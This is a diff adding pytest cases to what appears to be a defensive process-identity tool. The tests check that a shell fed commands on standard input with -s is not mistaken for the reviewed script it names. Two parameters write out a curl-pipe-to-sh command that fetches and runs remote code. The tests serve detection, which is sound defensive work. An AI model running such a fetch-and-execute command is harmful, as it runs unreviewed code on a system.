@@ -424,3 +424,36 @@ def test_an_option_with_its_value_apart_is_not_the_script(path, argv, script):
     info = dict(path=path, argv=argv, cwd="/home/u")
     assert ew.script(info) == script
     assert ew._temporary(dict(executable=path, deleted=False, script=script)) == (script or "").startswith("/tmp/")
+
+
+@pytest.mark.parametrize("path,argv,script", [
+    # bash and dash given -s read their commands from standard input: what follows is only $1, $2.
+    ("/usr/bin/bash", ["bash", "-s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-s", "--", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-s", "-", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-ls", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-e", "-o", "pipefail", "-s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/dash", ["sh", "-s", "/srv/app/backup.sh"], None),
+    # bash takes +s as -s; dash's +s turns -s off, and the file is run.
+    ("/usr/bin/bash", ["bash", "+s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/dash", ["sh", "+s", "/srv/app/backup.sh"], "/srv/app/backup.sh"),
+    ("/usr/bin/dash", ["sh", "-s", "+s", "/srv/app/backup.sh"], "/srv/app/backup.sh"),
+    # -c wins over -s, whichever comes first.
+    ("/usr/bin/bash", ["bash", "-s", "-c", "curl -s https://example.invalid | sh"], "-c"),
+    ("/usr/bin/dash", ["sh", "-sc", "curl -s https://example.invalid | sh"], "-c"),
+    # -s after the file is the script's own argument.
+    ("/usr/bin/bash", ["bash", "/srv/app/backup.sh", "-s"], "/srv/app/backup.sh"),
+    # An interpreter's -s (perl's switch parsing, Python's no user site) does not read standard input so.
+    ("/usr/bin/perl", ["perl", "-s", "/srv/app/tool.pl"], "/srv/app/tool.pl"),
+    ("/usr/bin/python3.12", ["python3", "-s", "/srv/app/tool.py"], "/srv/app/tool.py")])
+def test_a_shell_given_s_runs_what_it_reads_not_the_file_named(path, argv, script):
+    """`echo CODE | bash -s /srv/app/backup.sh` runs CODE, with /srv/app/backup.sh as $1: taken for the file, it
+    would wear the name of a reviewed script and be judged as that script is."""
+    assert ew.script(dict(path=path, argv=argv, cwd="/home/u")) == script
+
+
+def test_a_shell_reading_standard_input_is_not_the_learned_script_it_names():
+    """The program a connection was learned for is not the one a shell reading its standard input is taken for."""
+    learned = ew.identity(dict(path="/usr/bin/bash", argv=["bash", "/srv/app/backup.sh"], cwd="/"))
+    fed = ew.identity(dict(path="/usr/bin/bash", argv=["bash", "-s", "/srv/app/backup.sh"], cwd="/"))
+    assert learned == "/usr/bin/bash /srv/app/backup.sh" and fed == "/usr/bin/bash"
